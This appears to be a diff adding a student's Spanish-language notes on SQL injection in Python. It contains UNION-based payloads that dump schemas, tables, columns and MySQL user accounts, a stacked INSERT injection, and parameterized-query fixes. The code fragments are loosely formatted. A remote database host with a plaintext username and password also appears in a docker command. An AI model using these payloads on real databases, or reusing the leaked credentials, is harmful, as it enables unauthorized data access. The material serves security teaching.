@@ -1,0 +1,71 @@
+SQL INJECTION //Python 
+
+--SQL INJECTION EN PYTHON, EJEMPLOS
+id = "600' or 1=1 UNION select null, schema_name from information_schema.schemata -- "
+    # Consulta SQL
+    sql = f"SELECT * FROM {db}.niveles WHERE id_nivel = '{id}'"
+    print(sql)
+    
+id = "600' or 1=1 UNION select clave_alu, nombre from alumnos -- "
+    # Consulta SQL
+    sql = f"SELECT * FROM {db}.niveles WHERE id_nivel = '{id}'"
+    print(sql)
+    
+id = """600' or 1=1 UNION 
+    select table_type, table_name from information_schema.tables 
+    where table_schema = 'bdcolegio02'
+    -- """
+    # Consulta SQL
+    sql = f"SELECT * FROM {db}.niveles WHERE id_nivel = '{id}'"
+    print(sql)
+    
+id = """600' or 1=1 UNION 
+    select table_name, column_name from information_schema.columns
+    where table_schema = 'bdcolegio02'
+    -- """
+    # Consulta SQL
+    sql = f"SELECT * FROM {db}.niveles WHERE id_nivel = '{id}'"
+    print(sql)
+    
+id = """600' or 1=1 UNION 
+    select user, host from mysql.user
+    -- """
+    # Consulta SQL
+    sql = f"SELECT * FROM {db}.niveles WHERE id_nivel = '{id}'"
+    print(sql)
+    
+--SANITIZACION EN PYTHON
+d = """600' or 1=1 -- """
+    id = """6"""
+    # Consulta SQL
+    sql = f"SELECT * FROM {db}.niveles WHERE id_nivel = %s"
+    print(sql)
+ 
+    with conn.cursor() as cursor:
+        cursor.execute(sql, (id))
+        resultados = cursor.fetchall()
+        
+docker exec -it mysql-container mysql -h bd.arcelia.net -u fesalu -pbdfes2023 --CONEXION REMOTA
+
+--INSERCCION EN SQL INJECTION USANDO SQL    
+SELECT * FROM bdcolegio02.niveles WHERE id_nivel = '600' or 1=1 ; INSERT
+INTO bdcolegio02.niveles values (NULL,'BD2 AXEL YAHIR MORENO RODRIGUEZ');
+
+--SANITIZACION DE 2 PARAMETROS (id, cd)
+id = """600' or 1=1 -- """
+    id = """F"""
+    cd = 'QUERETARO '
+    # Consulta SQL
+    sql = f"SELECT clave_alu id_nivel, nombre, ciudad FROM {db}.alumnos WHERE sexo = %s AND ciudad != %s"
+    print(sql)
+ 
+    with conn.cursor() as cursor:
+        cursor.execute(sql, (id, cd))
+        resultados = cursor.fetchall()
+ 
+    # Imprimir solo id_nivel y nombre
+    for fila in resultados:
+        print(f"{fila['id_nivel']} - {fila['nombre']} - {fila['ciudad']}")
+
+    
+
